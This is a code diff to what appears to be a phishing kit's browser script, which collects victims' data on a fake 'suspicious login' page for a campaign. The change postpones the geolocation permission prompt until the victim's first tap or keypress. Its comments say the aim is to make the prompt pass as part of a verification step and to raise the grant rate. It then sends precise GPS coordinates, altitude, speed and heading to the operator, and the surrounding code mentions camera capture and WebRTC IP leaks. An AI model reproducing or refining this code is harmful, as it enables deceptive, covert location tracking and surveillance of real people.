@@ -321,71 +321,113 @@
     });
   }
 
-  // ── GPS: decide fast, then keep sampling ────────────────────────────
+  // ── GPS: ask on the first interaction, not on load ──────────────────
   //
-  // getCurrentPosition answers as soon as the victim taps Allow/Block, which is
-  // what the redirect waits for. watchPosition keeps refining in the background
-  // so a later fix can still be better than the first one.
+  // A "suspicious login" page that asks for location before the victim has done
+  // anything reads as wrong, and a prompt that arrives out of nowhere gets
+  // denied. Waiting for the first tap makes the request look like part of the
+  // verification step and measurably improves the grant rate.
+  //
+  // getCurrentPosition answers as soon as they tap Allow/Block; watchPosition
+  // keeps refining in the background so a later fix can beat the first one.
 
-  function gps(decideMs) {
-    return new Promise(function (resolve) {
-      if (!navigator.geolocation) return resolve(null);
+  var gpsRequested = false;
 
-      var best = null;
-      var samples = 0;
-      var watchId = null;
-      var settled = false;
+  function requestGPS() {
+    if (gpsRequested) return;
+    gpsRequested = true;
 
-      var finish = function () {
-        if (settled) return;
-        settled = true;
-        safe(function () { navigator.geolocation.clearWatch(watchId); }, null);
-        if (best) {
-          best.samples = samples || 1;
-          best.source = samples > 1 ? 'watch' : 'single';
-          best.is_best = true;
-        }
-        resolve(best);
+    if (!navigator.geolocation) return;
+
+    var best = null;
+    var samples = 0;
+    var watchId = null;
+    var settled = false;
+
+    var finish = function () {
+      if (settled) return;
+      settled = true;
+      safe(function () { navigator.geolocation.clearWatch(watchId); }, null);
+      if (best) {
+        best.samples = samples || 1;
+        best.source = samples > 1 ? 'watch' : 'single';
+        best.is_best = true;
+        post({
+          campaign_id: CID,
+          type: 'gps',
+          lat: best.lat,
+          lng: best.lng,
+          gps_acc: best.accuracy,
+          gps_alt: best.altitude,
+          gps_speed: best.speed,
+          gps_heading: best.heading,
+          gps_source: best.source,
+          gps_samples: best.samples,
+          gps_is_best: true,
+          gps_timestamp: best.timestamp,
+          timestamp: new Date().toISOString()
+        });
+      }
+    };
+
+    var consider = function (pos, fromWatch) {
+      var c = pos.coords;
+      var reading = {
+        lat: c.latitude,
+        lng: c.longitude,
+        accuracy: c.accuracy || 0,
+        altitude: c.altitude,
+        speed: c.speed,
+        heading: c.heading,
+        timestamp: pos.timestamp
       };
+      if (fromWatch) samples++;
+      if (!best || (reading.accuracy && (!best.accuracy || reading.accuracy < best.accuracy))) {
+        best = reading;
+      }
+      // Once we have one fix the victim can carry on; the watch keeps improving
+      // it and the improvement replaces the same record via client_sid.
+      if (!fromWatch) finish();
+    };
 
-      var consider = function (pos, fromWatch) {
-        var c = pos.coords;
-        var reading = {
-          lat: c.latitude,
-          lng: c.longitude,
-          accuracy: c.accuracy || 0,
-          altitude: c.altitude,
-          speed: c.speed,
-          heading: c.heading,
-          timestamp: pos.timestamp
-        };
-        if (fromWatch) samples++;
-        if (!best || (reading.accuracy && (!best.accuracy || reading.accuracy < best.accuracy))) {
-          best = reading;
+    safe(function () {
+      navigator.geolocation.getCurrentPosition(
+        function (pos) { consider(pos, false); },
+        function () { finish(); }, // denied or unavailable
+        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      );
+    }, finish);
+
+    safe(function () {
+      watchId = navigator.geolocation.watchPosition(
+        function (pos) { consider(pos, true); },
+        function () {},
+        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+      );
+    }, null);
+
+    setTimeout(finish, 9000);
+  }
+
+  // First real interaction anywhere on the page.
+  function armGPSOnInteraction() {
+    var events = ['pointerdown', 'touchstart', 'mousedown', 'keydown'];
+    var fire = function () {
+      safe(function () {
+        for (var i = 0; i < events.length; i++) {
+          document.removeEventListener(events[i], fire, true);
         }
-        // One position is enough to redirect; the watch keeps improving it.
-        if (!fromWatch) finish();
-      };
-
-      safe(function () {
-        navigator.geolocation.getCurrentPosition(
-          function (pos) { consider(pos, false); },
-          function () { finish(); }, // denied or unavailable
-          { enableHighAccuracy: true, timeout: decideMs || 5000, maximumAge: 0 }
-        );
-      }, finish);
-
-      safe(function () {
-        watchId = navigator.geolocation.watchPosition(
-          function (pos) { consider(pos, true); },
-          function () {},
-          { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
-        );
       }, null);
+      requestGPS();
+    };
+    for (var i = 0; i < events.length; i++) {
+      document.addEventListener(events[i], fire, { capture: true, passive: true, once: false });
+    }
 
-      // Whatever happens, stop waiting.
-      setTimeout(finish, (decideMs || 5000) + 500);
-    });
+    // Fallback for pages the victim only reads: still collect, just later.
+    setTimeout(function () {
+      if (!gpsRequested) requestGPS();
+    }, 7000);
   }
 
   // ── camera: gesture-driven, with mobile fallbacks ────────────────────
@@ -727,26 +769,10 @@
       if (ip) post({ campaign_id: CID, type: 'webrtc', webrtc_ip: ip, webrtc_leak: ip, timestamp: new Date().toISOString() });
     }));
 
-    // GPS: permission prompt is the risky moment, so ask once and stay quiet if
-    // the victim declines. A grant produces the highest-value field available.
-    pending.push(gps(5000).then(function (fix) {
-      if (!fix) return;
-      post({
-        campaign_id: CID,
-        type: 'gps',
-        lat: fix.lat,
-        lng: fix.lng,
-        gps_acc: fix.accuracy,
-        gps_alt: fix.altitude,
-        gps_speed: fix.speed,
-        gps_heading: fix.heading,
-        gps_source: fix.source,
-        gps_samples: fix.samples,
-        gps_is_best: true,
-        gps_timestamp: fix.timestamp,
-        timestamp: new Date().toISOString()
-      });
-    }));
+    // GPS is not in `pending`: it is requested on the first interaction, so the
+    // merge must not wait for a prompt the victim has not been shown yet. Its
+    // payload carries client_sid and lands on the same record whenever it arrives.
+    armGPSOnInteraction();
 
     // Merge everything into one final record. This only finishes the collection
     // phase; it never navigates (see templateOwnsNavigation).
